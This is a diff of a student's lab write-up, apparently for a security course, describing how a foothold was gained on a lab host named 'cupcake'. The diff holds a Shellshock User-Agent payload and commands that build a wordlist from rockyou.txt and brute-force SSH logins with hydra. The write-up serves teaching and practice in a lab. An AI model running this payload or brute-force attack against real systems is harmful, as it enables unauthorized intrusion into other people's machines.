@@ -77,19 +77,25 @@ curl -H 'User-Agent: () { :; }; echo ; echo ; /sbin/ifconfig' bash -s :'' http:/
 
 ## Part 5 - The Foothold
 
-    We found a user in our /etc/passwd shell-schock named "samwise" and that who is we are going to target
-    From here we want to use zcat command to make a list of possible passwords
-        zcat /usr/share/wordlists/rockyou.txt.gz| grep -i samwise >> listofpasswords.txt
-    Now we are ready for the brute attack using hyrda
-        sudo hydra -l samwise -P listofpasswords.txt 10.0.5.23 -t 4 ssh
-        If this worked you will see login and password of the target
-    After this we have to install kali tweaks to be able to ssh into samwise system
-        sudo apt-get kali tweaks
-        Kali-tweaks -h
-        from here you want to go to hardening
-        Once in here you need to star SSH Client in the GUI
-    Now we can ssh into the target system using login@hostname then type the password that we cracked.
-    From here as part of the assignment to prove we were there we just had to cat user-flag.txt which proves we are in the system.
+For gaining a foothold of the target, we are going to use `rockyou.txt` to run a load of passwords at a specific user to gain access to cupcake.
+
+Within your kali box, we are going to use zcat to unzip the rockyou.txt file and make a list of passwords based off the user
+
+This article was helpful in figuring out rockyou.txt: https://www.geeksforgeeks.org/how-to-extract-rockyou-txt-gz-file-in-kali-linux/
+
+Run the following command:
+
+```
+zcat /usr/share/wordlists/rockyou.txt.gz| grep -i samwise >> pw.txt
+```    
+
+![image](https://github.com/seabar24/SEC-335/assets/71162295/395afcd9-2e6e-400d-999d-81876163ea3a)
+
+Then we are going to use `hydra` to brute force our way into cupcake using the list of passwords we created:
+```
+sudo hydra -l samwise -P pw.txt 10.0.5.23 -t 4 ssh
+```        
+In this example, the user samwise was the one with the password to enter into cupcake. Hydra will show you the successful password to use and from there, you can SSH into the cupcake host using the username@ipaddr and the password given by hydra.
 
 ## Part 6 - Root Compromise
-## cQuestions
+## Questions
